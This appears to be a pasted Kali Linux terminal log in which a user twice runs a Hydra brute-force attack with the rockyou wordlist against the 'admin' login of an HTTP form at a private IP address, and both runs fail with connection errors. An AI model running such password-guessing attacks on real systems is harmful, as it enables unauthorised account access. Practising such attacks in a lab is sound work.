@@ -1,0 +1,57 @@
+ hydra -l admin -P /usr/share/wordlists/rockyou.txt 10.142.229.241 http-post-form "/login:username=^USER^&password=^PASS^:Invalid" -t 16 -V
+Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-04-23 10:48:21
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 14344399 login tries (l:1/p:14344399), ~896525 tries per task
+[DATA] attacking http-post-form://10.142.229.241:80/login:username=^USER^&password=^PASS^:Invalid
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "123456" - 1 of 14344399 [child 0] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "12345" - 2 of 14344399 [child 1] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "123456789" - 3 of 14344399 [child 2] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "password" - 4 of 14344399 [child 3] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "iloveyou" - 5 of 14344399 [child 4] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "princess" - 6 of 14344399 [child 5] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "1234567" - 7 of 14344399 [child 6] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "rockyou" - 8 of 14344399 [child 7] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "12345678" - 9 of 14344399 [child 8] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "abc123" - 10 of 14344399 [child 9] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "nicole" - 11 of 14344399 [child 10] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "daniel" - 12 of 14344399 [child 11] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "babygirl" - 13 of 14344399 [child 12] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "monkey" - 14 of 14344399 [child 13] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "lovely" - 15 of 14344399 [child 14] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "jessica" - 16 of 14344399 [child 15] (0/0)
+[ERROR] all children were disabled due too many connection errors
+0 of 1 target completed, 0 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-04-23 10:48:54
+                                                                                                                
+???(samiqws?kali)-[~]
+??$ hydra -l admin -P /usr/share/wordlists/rockyou.txt 10.142.229.241 http-post-form "/login:username=^USER^&password=^PASS^:Invalid" -t 16 -V
+Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-04-23 10:50:53
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 14344399 login tries (l:1/p:14344399), ~896525 tries per task
+[DATA] attacking http-post-form://10.142.229.241:80/login:username=^USER^&password=^PASS^:Invalid
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "123456" - 1 of 14344399 [child 0] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "12345" - 2 of 14344399 [child 1] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "123456789" - 3 of 14344399 [child 2] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "password" - 4 of 14344399 [child 3] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "iloveyou" - 5 of 14344399 [child 4] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "princess" - 6 of 14344399 [child 5] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "1234567" - 7 of 14344399 [child 6] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "rockyou" - 8 of 14344399 [child 7] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "12345678" - 9 of 14344399 [child 8] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "abc123" - 10 of 14344399 [child 9] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "nicole" - 11 of 14344399 [child 10] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "daniel" - 12 of 14344399 [child 11] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "babygirl" - 13 of 14344399 [child 12] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "monkey" - 14 of 14344399 [child 13] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "lovely" - 15 of 14344399 [child 14] (0/0)
+[ATTEMPT] target 10.142.229.241 - login "admin" - pass "jessica" - 16 of 14344399 [child 15] (0/0)
+[ERROR] all children were disabled due too many connection errors
+0 of 1 target completed, 0 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-04-23 10:51:26
+                                                                                                                
+???(samiqws?kali)-[~]
+??$ 
+
+
